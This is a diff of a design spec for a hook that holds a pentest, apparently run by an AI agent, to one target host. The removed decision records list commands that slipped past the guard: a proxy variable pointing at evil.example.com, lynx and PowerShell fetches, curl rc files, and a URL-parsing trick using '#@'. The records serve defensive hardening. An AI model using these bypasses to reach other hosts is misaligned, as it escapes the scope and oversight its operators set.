@@ -183,7 +183,7 @@ sequenceDiagram
     H-->>S: exit 2 when a host is not the target
 ```
 
-Relies on: a hook, not the prompt, holds the pentest to one target (D28); the guard judges each curl word (D192); other network tools are blocked by a list (D193); a shell on stdin is blocked (D194); and the entries drafted below.
+Relies on: a hook, not the prompt, holds the pentest to one target (D28); the guard judges each curl word (D192); other network tools are blocked by a list (D193); a shell on stdin is blocked (D194); a proxy blocks unless NO_PROXY names the target (D210); an rc file blocks unless `-q` (D211); the block list grows by name (D212); and the host ends where curl ends it (D213).
 
 ### Changes
 
@@ -245,33 +245,7 @@ No new file, option or dependency.
 
 ### Decisions to record
 
-#### D210 · 2026-11-30 · During a live pentest, a proxy variable in the command or the session blocks curl and wget, unless NO_PROXY or --noproxy names the target
-
-Why: v2.8.0 S3. On 2026-11-30, `http_proxy=http://evil.example.com:8080 curl http://127.0.0.1:5000/` passed the target guard, and curl sends each request through the proxy (O2). A proxy already in the session sends the target requests off the host too.
-Rejected: the command text only (a proxy set before the pentest still routes each request).
-Source: specs/target-host.md
-Status: active
-
-#### D211 · 2026-11-30 · During a live pentest, curl and wget with a default rc file are blocked unless -q or --no-config comes first
-
-Why: v2.8.0 S3. curl reads `~/.curlrc` and wget reads `~/.wgetrc` on each call, and either file can set a proxy or another host (O3). The guard checks only whether the file exists.
-Rejected: read the file and judge its lines (more code, and a second parser for a format the release step never needs), ignore the default files (a proxy line there still redirects every curl).
-Source: specs/target-host.md
-Status: active
-
-#### D212 · 2026-11-30 · The target guard's block list grows by name; it does not become an allow list
-
-Why: v2.8.0 S4. `lynx -dump http://evil.example.com/` and `powershell -c iwr ...` passed on 2026-11-30. The list adds ten common tools, and D193 stays as it is (O4).
-Rejected: an allow list of programs during a live pentest (each new release step needs a list change, as D193 says), leave the list as it is (the two forms keep passing).
-Source: specs/target-host.md
-Status: active
-
-#### D213 · 2026-11-30 · The target guard reads a URL's host where curl ends it, and refuses a backslash in the host part
-
-Why: v2.8.0 S2. `curl "http://127.0.0.2:8082#@127.0.0.1:5000/"` connects to 127.0.0.2, and the guard read 127.0.0.1 because it took the text after the last `@`. curl ends the host part at the first `/`, `?` or `#`. curl 7.76.1 reads `\` as part of the user name, and newer URL parsers read it as `/`.
-Rejected: follow curl 7.76.1 for `\` (another curl version connects to the other host), a full URL parser such as `urllib.parse` (it reads `\` and an empty port differently from curl too).
-Source: specs/target-host.md
-Status: active
+Recorded as D210, D211, D212, D213.
 
 ## Open items
 
